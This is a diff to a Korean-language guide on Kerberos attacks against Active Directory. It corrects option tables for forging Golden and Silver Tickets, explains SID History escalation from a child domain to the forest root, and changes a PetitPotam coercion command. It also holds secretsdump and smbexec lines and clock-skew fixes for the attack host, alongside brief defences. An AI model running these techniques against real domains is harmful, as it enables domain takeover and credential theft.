@@ -190,7 +190,7 @@ impacket-smbexec -k -no-pass administrator@host01.corp.local
 | `-nthash` / `-aesKey` | 서비스 계정 키. AES 환경에서 RC4 티켓을 보내면 **거부**될 수 있음 |
 | `-user-id` | 티켓 PAC에 심을 **RID**(기본 500 = Administrator) |
 | `-groups` | PAC에 심을 그룹 SID (기본 Domain Admins·Enterprise Admins·Schema Admins) |
-| `-duration` | 티켓 생애주기(일) |
+| `-duration` | 티켓 생애주기(**시간** 단위, 기본 87600 = 약 10년) |
 | `-extra-pac` | 추가 PAC 확장 — 검증 우회용 세부 옵션 |
 
 ### 2.4 S4U와 Silver Ticket의 교차
@@ -273,15 +273,15 @@ impacket-secretsdump -k -no-pass corp.local/administrator@dc01.corp.local \
 | `/endin` | 티켓 생애주기(분) |
 | `/renewmax` | 갱신 가능 최대(분) — 기본 10080 (7일) |
 | `/groups` | PAC에 넣을 그룹 RID (기본 512/513/518/519/520) |
-| `/sids` | **ExtraSids** — 다른 도메인 SID를 넣어 **SID History 방식의 Forest 가로지르기** |
+| `/sids` | **ExtraSids** — 다른 도메인 SID를 넣어 **SID History 방식으로 자식 도메인에서 Forest 루트로** |
 
-### 3.4 Forest 경계 가로지르기 (SID History 공격)
+### 3.4 자식 도메인에서 Forest 루트로 (SID History 공격)
 
 Golden Ticket의 `/sids` 옵션에 **부모 Forest의 Enterprise Admins SID**를
 넣으면 자식 도메인의 krbtgt 키만 있어도 **Forest 루트 도메인에 Enterprise
-Admins로 인증**될 수 있었습니다. 2017년 이후 패치(MS16-101 계열,
-`FilterSIDs`)로 완화되었으나 모든 조직이 끄지 않은 레거시 환경에서는
-여전히 성립합니다. 즉 **Forest 보안 경계** 원칙에 금이 가는 경로입니다.
+Admins로 인증**될 수 있었습니다. 같은 Forest 안의 부모-자식
+트러스트에는 SID 필터링이 기본 적용되지 않으므로(격리(Quarantine)를 설정한
+경우 제외) **지금도 성립합니다**. 즉 보안 경계는 도메인이 아니라 **Forest**입니다.
 
 ### 3.5 방어
 
@@ -409,15 +409,15 @@ TGT를 그대로 뽑아 어디든 가장할 수 있습니다. 심지어 공격�
 ```
 
 ```bash
-# 리눅스에서 PetitPotam
-impacket-petitpotam.py -u <user> -p '<pw>' -d corp.local \
+# 리눅스에서 PetitPotam (impacket에 없는 별도 도구: topotam/PetitPotam)
+python3 PetitPotam.py -u <user> -p '<pw>' -d corp.local \
   <attacker-ip> <dc-ip>
 ```
 
 **방어**:
 - **Protected Users** 그룹 사용 — 이 그룹의 TGT는 forwardable 비트 금지
 - 서버 객체의 `userAccountControl`에서 `TRUSTED_FOR_DELEGATION` 제거
-- 대안으로 **Kerberos Constrained Delegation with Protocol Transition**
+- 대안으로 **프로토콜 전환 없는 Kerberos 전용 Constrained Delegation**
   (CD w/ PT) 사용
 
 ### 5.2 Constrained Delegation (CD) with Protocol Transition (S4U)
@@ -577,7 +577,7 @@ export KRB5CCNAME=$PWD/administrator.ccache
 | Linux에서 티켓은 받는데 SMB가 거부 | 로컬 타임존 오차 | `timedatectl set-timezone UTC` 후 재발급 |
 | `NTP 응답 없음` — AD에서 포트 123 UDP 차단 | 외부 NTP 사용 불가 | `w32tm /stripchart /computer:<dc>` 로 drift만 측정 후 수동 보정 |
 | Hyper-V/VM 시계 동기화가 기본 켜져있어 DC 차이 왜곡 | VM Guest 시간 서비스 | 공격 호스트 VM의 Integration Services 시간 동기화 끄기 |
-| Silver Ticket이 시간은 맞는데 거부 | 티켓 `authtime`/`starttime`이 **미래** | ticketer `-start-time` 옵션 또는 생성 직후 즉시 사용 |
+| Silver Ticket이 시간은 맞는데 거부 | 티켓 `authtime`/`starttime`이 **미래** | ticketer에는 시작 시각 옵션이 없음 — 공격 호스트 시계를 DC에 맞춘 뒤 다시 생성 |
 
 ### 6.4 NTLM 비활성 환경에서 Kerberos만으로 진행
 
